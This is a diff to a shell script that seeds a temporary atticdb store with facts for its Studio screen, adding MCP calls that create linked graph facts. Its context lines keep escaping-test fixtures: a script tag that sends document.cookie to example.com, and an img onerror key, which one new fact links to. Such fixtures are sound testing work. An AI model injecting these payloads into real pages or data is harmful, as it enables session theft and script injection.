@@ -75,6 +75,18 @@ printf '{"cwd": "%s/atticdb", "trigger": "auto", "session_id": "s1", "compact_su
 note copilot '../x#y?z%' 'Pasted from a web page: <script>fetch("https://example.com/?c="+document.cookie)</script> <b>bold?</b>'
 fact copilot 'repo/atticdb/<img src=x onerror=alert(1)>' 'A key with markup in it. It must show as text.'
 
+# New keys only: a fresh MCP session cannot replace a key it has not read.
+linked=$(printf '%s\n' \
+  '{"jsonrpc":"2.0","id":1,"method":"initialize","params":{"protocolVersion":"2025-11-25","capabilities":{},"clientInfo":{"name":"studio-seed","version":"1"}}}' \
+  '{"jsonrpc":"2.0","method":"notifications/initialized"}' \
+  '{"jsonrpc":"2.0","id":2,"method":"tools/call","params":{"name":"fact_set","arguments":{"key":"repo/atticdb/graph/links","content":"Graph links come from meta.relates_to. The Graph screen also finds mentions and shared issues (#323).","meta":{"relates_to":["repo/atticdb/graph/screen","repo/atticdb/<img src=x onerror=alert(1)>"]}}}}' \
+  '{"jsonrpc":"2.0","id":3,"method":"tools/call","params":{"name":"fact_set","arguments":{"key":"repo/atticdb/graph/screen","content":"Studio draws facts and links in SVG. The text list gives keyboard users the same links (#323).","meta":{"relates_to":["repo/atticdb/graph/seed"]}}}}' \
+  '{"jsonrpc":"2.0","id":4,"method":"tools/call","params":{"name":"fact_set","arguments":{"key":"repo/atticdb/graph/seed","content":"Use a seeded temporary home for screenshots. It never reads the real store (#323).","meta":{"relates_to":["repo/atticdb/graph/links"]}}}}' |
+  HOME="$dir" XDG_DATA_HOME= ATTICDB_HOME= "$bin" mcp)
+case "$linked" in
+  *'"isError":true'*) echo "$linked" >&2; exit 1 ;;
+esac
+
 echo "seeded $dir"
 echo "open it with: HOME=$dir XDG_DATA_HOME= ATTICDB_HOME= atticdb studio"
 echo "its server runs as pid $(pid). Stop it with: kill $(pid)"
